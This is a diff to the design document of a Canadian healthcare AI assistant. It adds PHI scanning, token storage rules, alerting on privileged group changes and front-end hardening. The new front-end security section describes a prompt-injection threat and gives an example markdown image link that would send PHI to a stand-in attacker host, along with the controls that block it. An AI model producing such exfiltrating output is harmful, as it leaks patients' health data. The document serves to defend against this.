@@ -2,10 +2,11 @@
 
 |              |                                  |
 | ------------ | -------------------------------- |
-| Status       | v0.1 (draft for MVP)             |
+| Status       | v0.2 (draft for MVP)             |
 | Owner        | simonangel-fong                  |
 | Last updated | 2026-12-18                       |
 | Requirements | [PRD v1.0](prd.md)               |
+| Security     | [Threat Model](threat-model.md), [PIA](privacy-impact-assessment.md) |
 
 ---
 
@@ -190,7 +191,7 @@ The audit API runs **parameterized** Athena queries (no string-built SQL) over `
 
 ```mermaid
 flowchart LR
-  PR[Pull request] --> CHK[fmt, validate, lint, unit tests,<br/>checkov, ADR-link check]
+  PR[Pull request] --> CHK[fmt, validate, lint, unit tests,<br/>checkov, ADR-link check,<br/>runbook PHI scan]
   CHK --> PLAN[terraform plan]
   PLAN --> MERGE[Merge to master]
   MERGE --> RES[Residency check]
@@ -198,6 +199,8 @@ flowchart LR
   APPLY --> KBS[Runbook sync + KB ingestion]
   KBS --> MAN[Write release manifest → audit bucket evidence/]
 ```
+
+The **runbook PHI scan** checks every file under `kb/runbooks/` for PHI patterns (Ontario health card numbers, dates of birth next to names, phone numbers, email addresses, postal codes). Any match fails the PR, so PHI never reaches the knowledge base (threat T-27). False positives are cleared with an inline allow marker that a reviewer must approve.
 
 The **residency check** resolves every configured model ID. For inference profiles it calls `GetInferenceProfile` and fails if any destination region is outside Canada, or if any model ARN has no region (global routing). For foundation models it checks that the model is invoked in `ca-central-1`.
 
@@ -303,7 +306,7 @@ Lifecycle (audit bucket): Glacier Deep Archive at 90 d, expire after the retenti
 }
 ```
 
-Other event types: `access_denied`, `guardrail_intervention`, `anomaly_alert`, `user_blocked`, `auditor_query`.
+Other event types: `access_denied`, `guardrail_intervention`, `anomaly_alert`, `user_blocked`, `auditor_query`, `group_changed`, `user_created`, `user_disabled`.
 
 ## 8. Security design
 
@@ -312,6 +315,18 @@ Other event types: `access_denied`, `guardrail_intervention`, `anomaly_alert`, `
 - Cognito: TOTP MFA required, admin-created users only, strong password policy, 15-minute access tokens, 8-hour refresh limit.
 - Authorization happens at two layers: the API Gateway authorizer validates the token, and each Lambda checks the group against the route and the profile.
 - The user ID for data access comes from the token `sub` claim only. Users can only access their own session IDs.
+- **Token storage (T-02):** the web UI keeps access and ID tokens **in memory only**, never in `localStorage` or `sessionStorage`. A page reload signs in again silently through the Cognito refresh flow, or prompts the user. The strict CSP (§8.6) limits what injected script could do.
+
+**Privileged change monitoring (T-04)**
+
+An admin could add their own account to `clinician` or `auditor` and gain PHI access. This is detected and alerted, not just logged:
+
+| Change path                     | Detection                                                                                     |
+| ------------------------------- | --------------------------------------------------------------------------------------------- |
+| Through the admin API           | The admin Lambda writes a `group_changed` audit event (actor, target user, group, before/after) before calling Cognito. If the audit write fails, the change is refused |
+| Outside the app (console, CLI)  | An EventBridge rule on CloudTrail events for `AdminAddUserToGroup`, `AdminRemoveUserFromGroup`, `AdminCreateUser` and `AdminDisableUser` sends them to SNS and the audit stream |
+
+Alerts go to the privacy officer for **any** change to `clinician` or `auditor` membership, and are raised as **critical** when the actor and the target are the same person. The admin API also refuses self-assignment to `clinician` or `auditor`. Group membership is reviewed quarterly (PIA R5).
 
 ### 8.2 IAM (least privilege)
 
@@ -322,7 +337,7 @@ Other event types: `access_denied`, `guardrail_intervention`, `anomaly_alert`, `
 | Finance Lambda        | `usage_agg` read. Read/presign on `app/reports/*`                                           |
 | Audit Lambda          | Athena on the audit database. Read on `audit/*` and `audit/evidence/*` (audit bucket). Read/write on `app/athena-results/*` |
 | Report Lambda         | `ce:GetCostAndUsage`. `usage_agg` read. Write on `app/reports/*` and `audit/evidence/finance-reports/*` |
-| Admin Lambda          | Cognito admin actions on the user pool only. Write on `user_flags`                          |
+| Admin Lambda          | Cognito admin actions on the user pool only. Write on `user_flags`. Firehose PutRecord (audit events) |
 | CI deploy role (OIDC) | Terraform-managed resources. Assumable only from this repository's `master` branch          |
 | Evaluation role       | Invoke all candidate models, including US-region reference models. Never attached to application workloads |
 
@@ -356,6 +371,19 @@ Key rotation is enabled. Key policies grant decrypt only to the roles listed in 
 | Denied topics            | –                                             | Definitive diagnosis, prescribing instructions |
 | Contextual grounding     | Optional (if available in region)             | Optional (if available in region)            |
 
+### 8.6 Front-end security
+
+Model output is untrusted content. If the UI rendered it as HTML or loaded images from it, a prompt injection could make the **browser** send PHI to an outside URL (for example `![x](https://attacker.example/?d=<PHI>)`). No internet egress from Lambda doesn't stop this, because the browser makes the request (T-24).
+
+| Control                 | Design                                                                                                  |
+| ----------------------- | ------------------------------------------------------------------------------------------------------- |
+| Output rendering        | Model output is rendered as plain text plus a safe markdown subset (paragraphs, lists, bold, code). Raw HTML is escaped. Images aren't rendered. Links are shown as plain text, never auto-loaded or previewed |
+| Sanitization            | A markdown renderer with HTML disabled, followed by a DOM sanitizer (e.g. DOMPurify) with an allowlist of tags |
+| Content Security Policy | `default-src 'self'; script-src 'self'; style-src 'self'; img-src 'self'; connect-src 'self' https://<api-domain> https://cognito-idp.ca-central-1.amazonaws.com https://<cognito-domain>; frame-ancestors 'none'; base-uri 'self'; form-action 'self'` |
+| Other headers           | HSTS, `X-Content-Type-Options: nosniff`, `Referrer-Policy: no-referrer`, set by a CloudFront response headers policy |
+| API caching             | All API responses return `Cache-Control: no-store`, so PHI isn't cached by the browser or any intermediary (T-10) |
+| Dependencies            | Front-end packages pinned and scanned (Dependabot). No third-party scripts, analytics or CDNs at runtime |
+
 ## 9. Model evaluation harness
 
 | Item        | Design                                                                                              |
@@ -374,7 +402,7 @@ Key rotation is enabled. Key policies grant decrypt only to the roles listed in 
 | Logs     | Structured JSON (request ID, user ID, profile, latency, token counts, outcome). **Never prompt or answer text** |
 | Metrics  | Custom metrics: latency, tool rounds, guardrail interventions, cap rejections, audit write failures, timeouts. Bedrock runtime metrics |
 | Dashboard | Operations dashboard (admin/DevOps). No PHI                                                          |
-| Alarms   | 5xx rate, Bedrock throttling, timeouts, audit write failures (critical), anomaly alerts, budget thresholds |
+| Alarms   | 5xx rate, Bedrock throttling, timeouts, audit write failures (critical), anomaly alerts, privileged group changes (critical on self-assignment), budget thresholds |
 | Tracing  | X-Ray on API Gateway and Lambda (metadata only)                                                        |
 
 ## 11. Repository layout
@@ -443,6 +471,7 @@ These are verified early in development and recorded as ADRs where a decision fo
 | ADR-008 | Audit storage: two-bucket layout, Object Lock mode per environment, 7-year retention |
 | ADR-009 | Profiles and prompts bundled with the Lambda package                     |
 | ADR-010 | Anomaly detection thresholds                                             |
+| ADR-011 | Front-end output rendering and token storage                             |
 
 ## 16. Risks
 
